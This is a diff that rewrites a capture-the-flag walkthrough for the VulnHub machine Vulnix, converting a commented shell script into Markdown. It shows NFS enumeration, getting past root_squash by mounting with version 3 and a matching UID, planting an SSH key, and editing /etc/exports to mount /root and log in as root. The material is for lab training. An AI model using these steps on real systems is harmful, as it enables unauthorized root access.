@@ -1,130 +1,109 @@
-################################################################################
-# Vulnix NFS-Based Privilege Escalation Walkthrough
-# 
-# Objective: To capture the Trophy.txt flag on the system through the NFS 
-# mounted remotely.
-#
-# References:
-# - https://medium.com/@mr.tripathy/hacklab-vulnix-vulnhub-08892493c24d
-# - https://medium.com/@ivandano77/vulnix-writeup-vulnhub-intermediate-machine-2a7ddb0cb4c5
-################################################################################
+# NFS-Based Privilege Escalation Walkthrough
 
-################################################################################
-# STAGE 1: Accessing the remote NFS mount running on Port 2049
-################################################################################
+## Objective
 
-# ============================================================================
-# STEP 1: Identify open ports running on the system
-# ============================================================================
-# Running a scan to identify open ports running on the system
-# Findings:
-#   - Port 22: OpenSSH 5.9 running
-#   - Port 111: specifies rpc bind
-#   - Port 2049: active with NFS
-#
-nmap -A -T4 -p- <Target_IP>
+To capture the Trophy.txt flag on the system through the NFS mounted remotely.
 
+## Stage 1: Accessing the remote NFS mount running on Port 2049
 
-# ============================================================================
-# STEP 2: Exploit the NFS mounted on Port 2049
-# ============================================================================
-# Display the NFS mount information
-# Access to the NFS is through user 'Vulnix' and is set by default to '/home/vulnix *'
-#
-showmount -e <target_ip>
+### Step 1
 
-# Create a new directory and mount the NFS to it
-sudo mount -t nfs -o <target_ip>:/home/vulnix /tmp/vulnix_nfs
+- Running a scan to identify open ports running on the system
+  ```
+  nmap -A -T4 -p- <Target_IP>
+  ```
+- **Findings:**
+  - **Port 22:** OpenSSH 5.9 running
+  - **Port 111:** specifies rpc bind
+  - **Port 2049:** active with NFS
 
+### Step 2
 
-# ============================================================================
-# STEP 3: Handle Permission Denied Error due to root_squash
-# ============================================================================
-# Once mounted, accessing the folders within comes up with a Permission denied error
-# This is due to the 'root_squash' feature:
-#   - Prevents root users on a client machine from accessing files on the NFS server as root
-#   - UID is mapped to a non-privileged UID on the server
-#   - The value is assigned as 'nobody'
-#
-# Note: No commands needed for this step - just understanding the issue
+- Proceeding to lookup options to exploit the NFS mounted on Port 2049
+- Display the NFS mount information through:
+  ```
+  showmount -e <target_ip>
+  ```
+- Access to the NFS is through user 'Vulnix' and is set by default to `/home/vulnix *`
+- Create a new directory and mount the NFS to it:
+  ```
+  sudo mount -t nfs -o <target_ip>:/home/vulnix /tmp/vulnix_nfs
+  ```
 
+### Step 3
 
-# ============================================================================
-# STEP 4: Override root_squash by specifying NFS version 3
-# ============================================================================
-# Solution: Specify version number as 3, which defaults the UID to 2008
-# Unmount and remount the NFS with new parameters
-#
-sudo umount /tmp/vulnix_nfs
-sudo mount -t nfs -o rw,vers=3 <target_ip>:/home/vulnix /tmp/vulnix_nfs
+- Once mounted, accessing the folders within comes up with a Permission denied error
+- This is due to the **'root_squash'** feature: This feature prevents root users on a client machine from accessing the files on the NFS server as a root user
+- Therefore the UID is mapped to a non-privileged UID on the server
+- On looking up the permissions, the value is assigned as 'nobody'
 
-# Create a new user with the UID as 2008
-sudo adduser -u 2008 vulnix
+### Step 4
 
-# Switch users on the terminal to the new user 'vulnix'
-su - vulnix
+- After an exhaustive search, a solution to this issue is to specify the version number as 3, which defaults the UID to 2008
+- Unmount and remount the NFS through:
+  ```
+  sudo mount -t nfs -o rw,vers=3 <target_ip>:/home/vulnix vulnix/Mount_privesc
+  ```
+- Now that the UID is assigned, create a new user with the UID as 2008:
+  ```
+  sudo adduser -u 2008 vulnix
+  ```
+- Switch users on the terminal to the new user 'vulnix'
+- We can now navigate the file system with read and write permissions
 
-# Now you can navigate the file system with read and write permissions
+---
 
+## Stage 2: Connect to the NFS server as the newly added user
 
-################################################################################
-# STAGE 2: Connect to the NFS server as the newly added user
-################################################################################
+### Step 1
 
-# ============================================================================
-# STEP 1: Establish SSH connection setup with key-based authentication
-# ============================================================================
-# Create a '.ssh' directory and an 'authorized_keys' file
-# Add the RSA public key of the attack box to the list of Authorized keys
+- Establish an SSH connection to the server
+- Create a `.ssh` directory and an `authorized_keys` file, add the RSA public key of the attack box to the list of Authorized keys
+- Generating ssh-rsa keys (Public and other):
+  ```
+  keygen -t ssh-rsa
+  ```
+- This creates the `id_rsa` and `id_rsa.pub` files, copy the public key into the `authorized_keys` folder:
+  ```
+  echo "<Public_key_Long_string>" > authorized_keys
+  ```
 
-# Generate ssh-rsa keys (Public and Private)
-ssh-keygen -t ssh-rsa
+### Step 2
 
-# This creates the 'id_rsa' and 'id_rsa.pub' files
-# Copy the public key into the 'authorized_keys' folder
-echo "<Public_key_Long_string>" > ~/.ssh/authorized_keys
+- Login through SSH as user 'vulnix' (UID= 2008):
+  ```
+  ssh -o 'PubkeyAcceptedKeyTypes +ssh-rsa' -i .ssh/id_rsa vulnix@<target_ip>
+  ```
+- Using the `sudo -l` command, we find 'vulnix' has access to `/etc/exports` through sudoedit
+- Make changes to the `/etc/exports` file by adding `/root (rw,no_root_squash)`
+- This makes it possible to access files in the /root directory
 
+### Step 3
 
-# ============================================================================
-# STEP 2: Login as vulnix user and escalate privileges
-# ============================================================================
-# Login through SSH as user 'vulnix' (UID= 2008)
-ssh -o 'PubkeyAcceptedKeyTypes +ssh-rsa' -i ~/.ssh/id_rsa vulnix@<target_ip>
+- Create a new directory to mount the NFS with the new path and restart the system for changes to take effect
+- Mount the NFS back with the path specified as '/root':
+  ```
+  sudo mount -t nfs -o rw,vers=3 <TargetIP>:/root /Vulnix/vul_root
+  ```
+- Switch to root user:
+  ```
+  sudo su
+  ```
 
-# Check sudo privileges - find that vulnix has access to '/etc/exports' through sudoedit
-sudo -l
+### Step 4
 
-# Edit the '/etc/exports' file using sudoedit
-sudoedit /etc/exports
-# Add the following line to the file:
-#   /root (rw,no_root_squash)
-# This makes it possible to access files in the /root directory
+- To try signing in as root, we perform the same steps as previously to setup and establish an SSH connection through root:
+  ```
+  mkdir .ssh && ssh-keygen -t ssh-rsa
+  ```
+- SSH into the file system as root:
+  ```
+  ssh -o 'PubkeyAcceptedKeyTypes +ssh-rsa' -i .ssh/id_rsa root@<target_IP>
+  ```
 
+---
 
-# ============================================================================
-# STEP 3: Mount the /root directory via NFS
-# ============================================================================
-# Create a new directory to mount the NFS with the new path
-mkdir -p ~/Vulnix/vul_root
+## References
 
-# Mount the NFS with the path specified as '/root'
-sudo mount -t nfs -o rw,vers=3 <TargetIP>:/root ~/Vulnix/vul_root
-
-# Switch to root user
-sudo su
-
-
-# ============================================================================
-# STEP 4: Establish SSH connection as root user
-# ============================================================================
-# Setup SSH key authentication for root user
-mkdir -p ~/.ssh && ssh-keygen -t ssh-rsa
-
-# Copy the public key to authorized_keys
-echo "<Root_Public_key_Long_string>" >> ~/.ssh/authorized_keys
-
-# SSH into the file system as root
-ssh -o 'PubkeyAcceptedKeyTypes +ssh-rsa' -i ~/.ssh/id_rsa root@<target_IP>
-
-# You can now access the /root directory and capture the Trophy.txt flag
-cat /root/Trophy.txt
+- https://medium.com/@mr.tripathy/hacklab-vulnix-vulnhub-08892493c24d
+- https://medium.com/@ivandano77/vulnix-writeup-vulnhub-intermediate-machine-2a7ddb0cb4c5
